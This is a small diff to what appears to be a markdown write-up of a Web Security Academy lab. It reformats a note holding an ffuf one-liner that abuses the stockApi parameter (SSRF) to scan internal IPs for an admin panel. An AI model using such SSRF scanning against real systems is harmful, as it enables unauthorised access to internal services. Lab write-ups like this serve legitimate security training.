@@ -84,9 +84,9 @@
 
     > NOTE:<br>
     > heres a one liner LOLOLOL <br>
-    ```
-    ffuf -w ips.txt:IP -u https://uuid.web-security-academy.net/product/stock -d "stockApi=http://IP:8080/admin" -fc 500
-    ```
+    > ```
+    > ffuf -w ips.txt:IP -u https://uuid.web-security-academy.net/product/stock -d "stockApi=http://IP:8080/admin" -fc 500
+    > ```
     > `ips.txt` is a custom wordlist for ip addresses.
 
 </details>
